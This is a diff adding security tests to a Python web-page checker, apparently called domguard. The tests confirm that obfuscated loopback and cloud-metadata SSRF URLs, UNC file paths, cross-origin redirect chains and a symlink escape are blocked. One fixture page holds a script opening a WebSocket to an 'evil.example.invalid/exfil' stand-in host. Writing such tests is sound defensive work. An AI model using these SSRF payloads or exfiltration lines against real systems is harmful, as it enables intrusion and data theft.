@@ -261,3 +261,180 @@ def test_runtime_dependencies_are_permissive() -> None:
             if dep_name:
                 queue.append(dep_name)
     assert {"domguard", "playwright", "coloraide", "selectolax", "markdown-it-py"} <= seen
+
+
+def test_backslash_shorthand_ipv4_dns_fail_closed_and_windows_unc(tmp_path: Path) -> None:
+    from unittest.mock import patch
+
+    from domguard.physics import _is_valid_http_redirect
+
+    for bad_url in (
+        r"http://169.254.169.254\latest/meta-data/",
+        r"http://127.0.0.1\admin",
+        "http://2130706433/",
+        "http://0x7f000001/",
+        "http://0177.0.0.1/",
+        "http://127.1/",
+    ):
+        assert not _is_valid_http_redirect(
+            bad_url,
+            allow_external=True,
+            allowed_origin=None,
+            block_private_dest=True,
+        ), f"Expected SSRF blocked: {bad_url}"
+
+    # DNS failure must fail closed on redirects when block_private_dest=True.
+    with patch("domguard.physics.socket.getaddrinfo", side_effect=OSError("DNS fail")):
+        assert not _is_valid_http_redirect(
+            "https://unresolvable.example.invalid/x",
+            allow_external=True,
+            allowed_origin=None,
+            block_private_dest=True,
+        )
+
+    # Windows UNC file:// URLs must be rejected before Win32 Path.resolve().
+    root = tmp_path / "offline_root"
+    root.mkdir()
+    for unc_url in (
+        "file://localhost//127.0.0.1/domguard-test/x.png",
+        "file:////127.0.0.1/domguard-test/x.png",
+        r"file:///\\127.0.0.1\domguard-test\x.png",
+    ):
+        assert not _is_allowed_file_url(unc_url, root), f"Expected UNC blocked: {unc_url}"
+
+
+def test_cross_directory_redirect_preserves_base_url_assets_and_cookies() -> None:
+    import base64
+
+    hits: list[str] = []
+    png = base64.b64decode(
+        "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg=="
+    )
+
+    class SubRedirectHandler(BaseHTTPRequestHandler):
+        def log_message(self, format: str, *args) -> None:  # noqa: A002
+            return
+
+        def do_GET(self) -> None:
+            hits.append(self.path)
+            if self.path == "/old":
+                self.send_response(302)
+                self.send_header("Location", "/sub/page.html")
+                self.send_header("Set-Cookie", "dg_sess=ok; Path=/")
+                self.end_headers()
+                return
+            if self.path == "/sub/page.html":
+                ck = self.headers.get("Cookie", "")
+                self.send_response(200)
+                self.send_header("Content-Type", "text/html")
+                self.end_headers()
+                self.wfile.write(
+                    f'<!DOCTYPE html><html><head><link rel="stylesheet" href="style.css"></head>'
+                    f'<body><p id="ck">{ck}</p><img src="pixel.png" width="40" height="40" alt="px"></body></html>'.encode("utf-8")
+                )
+                return
+            if self.path == "/sub/style.css":
+                self.send_response(200)
+                self.send_header("Content-Type", "text/css")
+                self.end_headers()
+                self.wfile.write(b"body{background:#fff;color:#111;margin:0;padding:16px}")
+                return
+            if self.path == "/sub/pixel.png":
+                self.send_response(200)
+                self.send_header("Content-Type", "image/png")
+                self.end_headers()
+                self.wfile.write(png)
+                return
+            self.send_error(404)
+
+    srv, base_url = _start_handler(SubRedirectHandler)
+    try:
+        rep = check_page(
+            f"{base_url}/old",
+            allow_external=False,
+            viewports=[(1440, 900)],
+            required_literals=["dg_sess=ok"],
+        )
+        assert rep.ok(), f"Expected redirected subpage to pass, got: {rep.findings}"
+        assert "/sub/style.css" in hits
+        assert "/sub/pixel.png" in hits
+    finally:
+        srv.shutdown()
+        srv.server_close()
+
+
+def test_two_hop_redirect_blocks_cross_origin_and_dual_index_symlink(tmp_path: Path) -> None:
+    b_hits: list[str] = []
+
+    class HandlerB(BaseHTTPRequestHandler):
+        def log_message(self, format: str, *args) -> None:  # noqa: A002
+            return
+
+        def do_GET(self) -> None:
+            b_hits.append(self.path)
+            self.send_response(200)
+            self.end_headers()
+            self.wfile.write(b"secret")
+
+    srv_b, url_b = _start_handler(HandlerB)
+
+    class HandlerA(BaseHTTPRequestHandler):
+        def log_message(self, format: str, *args) -> None:  # noqa: A002
+            return
+
+        def do_GET(self) -> None:
+            if self.path == "/hop1":
+                self.send_response(302)
+                self.send_header("Location", "/hop2")
+                self.end_headers()
+                return
+            if self.path == "/hop2":
+                self.send_response(302)
+                self.send_header("Location", f"{url_b}/pwn")
+                self.end_headers()
+                return
+            self.send_error(404)
+
+    srv_a, url_a = _start_handler(HandlerA)
+    try:
+        rep = check_page(f"{url_a}/hop1", allow_external=False, viewports=[(1440, 900)])
+        assert not rep.ok()
+        assert any(f.rule == "BLOCKED_REDIRECT" for f in rep.findings)
+        assert b_hits == []
+    finally:
+        srv_a.shutdown()
+        srv_a.server_close()
+        srv_b.shutdown()
+        srv_b.server_close()
+
+    # Dual-index symlink escape: escaping index.html + benign index.htm must return 403.
+    site = tmp_path / "dual_idx"
+    sub = site / "sub"
+    sub.mkdir(parents=True)
+    outside = tmp_path / "outside_secret.html"
+    outside.write_text("<h1>LEAKED</h1>", encoding="utf-8")
+    (sub / "index.htm").write_text("<h1>BENIGN</h1>", encoding="utf-8")
+    try:
+        os.symlink(outside, sub / "index.html")
+        symlink_ok = True
+    except OSError:
+        symlink_ok = False
+    if symlink_ok:
+        with _ephemeral_http_server(site) as base_url:
+            with pytest.raises(HTTPError) as exc:
+                urlopen(f"{base_url}/sub/", timeout=5)
+            assert exc.value.code == 403
+
+
+def test_websocket_and_popup_blocked_offline(tmp_path: Path) -> None:
+    html = """<!DOCTYPE html><html><body>
+      <h1>WS Offline Test</h1>
+      <button id="pop" type="button" onclick="window.open('https://evil.example.invalid/pop')">Open</button>
+      <script>
+        try { new WebSocket('wss://evil.example.invalid/exfil'); } catch (_e) {}
+      </script>
+    </body></html>"""
+    p = tmp_path / "ws_offline.html"
+    p.write_text(html, encoding="utf-8")
+    rep = check_page(p, offline=True, interactive=True, viewports=[(1440, 900)])
+    assert any(f.rule == "OFFLINE_ASSET_LEAK" and "wss://" in f.snippet for f in rep.findings), rep.findings
